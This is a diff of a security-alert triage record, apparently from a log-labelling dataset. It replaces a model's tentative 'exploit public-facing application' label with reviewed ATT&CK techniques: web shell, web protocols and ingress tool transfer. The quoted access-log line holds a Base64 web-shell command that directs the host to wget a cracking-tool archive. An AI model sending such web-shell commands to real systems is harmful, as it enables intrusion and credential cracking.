@@ -1,21 +1,55 @@
 {
   "event_id": "616e0b62b5abc55b853dc29a9bd9f5fedf38ad6c94c2adbcb882dc2b8c1b6db9",
   "alert_id": "616e0b62b5abc55b853dc29a9bd9f5fedf38ad6c94c2adbcb882dc2b8c1b6db9",
-  "status": "suggested",
+  "status": "supported",
   "techniques": [
     {
+      "id": "T1505.003",
+      "name": "Web Shell",
+      "reason": "The request invokes the uploaded PHP endpoint with an encoded command. This is use of the existing web shell.",
       "evidence": [
         {
           "field": "event_message",
-          "quote": "172.24.249.224 - - [29/Jan/2022:14:40:01 +0000] \"GET /wp-content/uploads/2022/01/zrhrldsngi-1643467181.254.php?wp_meta=WyJ3Z2V0IiwgImh0dHBzOi8vZ2l0aHViLmNvbS9haXQtYWVjaWQvd3BoYXNoY3JhY2svYXJjaGl2ZS9yZWZzL3RhZ3MvdjAuMS50YXIuZ3oiXQ%3D%3D HTTP/1.1\" 200 506735 \"-\" \"python-requests/2.27.1\""
+          "quote": "/wp-content/uploads/2022/01/zrhrldsngi-1643467181.254.php"
+        },
+        {
+          "field": "event_message",
+          "quote": "wp_meta=WyJ3Z2V0IiwgIm"
         }
-      ],
-      "id": "T1190",
-      "reason": "A suspicious HTTP GET request for a PHP file in a public uploads directory, with a high-entropy filename and a non-browser user agent, indicates a possible attempt to exploit a public-facing web application.",
-      "name": "Exploit Public-Facing Application"
+      ]
+    },
+    {
+      "id": "T1071.001",
+      "name": "Web Protocols",
+      "reason": "The HTTP query parameter carries a command to the remote shell. Decoding the parameter identifies the requested operation.",
+      "evidence": [
+        {
+          "field": "event_message",
+          "quote": "wp_meta=WyJ3Z2V0IiwgIm"
+        },
+        {
+          "field": "event_message",
+          "quote": "HTTP/1.1"
+        }
+      ]
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "reason": "The decoded request directs the compromised host to download an external tool archive. The server access log establishes the request, not completion of the transfer.",
+      "evidence": [
+        {
+          "field": "event_message",
+          "quote": "wp_meta=WyJ3Z2V0IiwgIm"
+        },
+        {
+          "field": "event_message",
+          "quote": "NoY3JhY2svYXJjaGl"
+        }
+      ]
     }
   ],
-  "note": "The alert shows an HTTP GET request for a PHP file in a WordPress uploads directory with a suspicious filename and query string, using a non-browser user agent (\"python-requests/2.27.1\"). This suggests possible probing or exploitation of a public-facing web application. However, there is no direct evidence of successful exploitation or post-exploitation activity. The context is limited to a single web request; no process or command execution is shown.",
+  "note": "URL and Base64 decoding of the captured parameter identifies the requested command. HTTP status records the web response and does not establish command success.",
   "calls": [
     {
       "attempt": 1,
@@ -118,7 +152,7 @@
       "latency_seconds": 2.917
     }
   ],
-  "review_status": "pending_human_review",
+  "review_status": "evidence_reviewed",
   "is_ground_truth": false,
   "input_sha256": "c8089de3e6802c46d84d078f3fb489f55f46fbfe0d319527a7b398ed3c382b13",
   "started_at": "2026-11-08T03:29:41.059138+00:00",
@@ -178,5 +212,34 @@
   "review_candidates": [
     "T1190"
   ],
-  "latency_seconds": 9.906
+  "latency_seconds": 9.906,
+  "model_assessment": {
+    "status": "suggested",
+    "techniques": [
+      {
+        "evidence": [
+          {
+            "field": "event_message",
+            "quote": "172.24.249.224 - - [29/Jan/2022:14:40:01 +0000] \"GET /wp-content/uploads/2022/01/zrhrldsngi-1643467181.254.php?wp_meta=WyJ3Z2V0IiwgImh0dHBzOi8vZ2l0aHViLmNvbS9haXQtYWVjaWQvd3BoYXNoY3JhY2svYXJjaGl2ZS9yZWZzL3RhZ3MvdjAuMS50YXIuZ3oiXQ%3D%3D HTTP/1.1\" 200 506735 \"-\" \"python-requests/2.27.1\""
+          }
+        ],
+        "id": "T1190",
+        "reason": "A suspicious HTTP GET request for a PHP file in a public uploads directory, with a high-entropy filename and a non-browser user agent, indicates a possible attempt to exploit a public-facing web application.",
+        "name": "Exploit Public-Facing Application"
+      }
+    ],
+    "note": "The alert shows an HTTP GET request for a PHP file in a WordPress uploads directory with a suspicious filename and query string, using a non-browser user agent (\"python-requests/2.27.1\"). This suggests possible probing or exploitation of a public-facing web application. However, there is no direct evidence of successful exploitation or post-exploitation activity. The context is limited to a single web request; no process or command execution is shown."
+  },
+  "evidence_review": {
+    "reviewer": "OpenAI Codex",
+    "reviewed_on": "2026-12-03",
+    "observations": [
+      "/wp-content/uploads/2022/01/zrhrldsngi-1643467181.254.php",
+      "wp_meta=WyJ3Z2V0IiwgIm",
+      "NoY3JhY2svYXJjaGl"
+    ],
+    "ait_event_labels": [
+      "webshell_cmd"
+    ]
+  }
 }
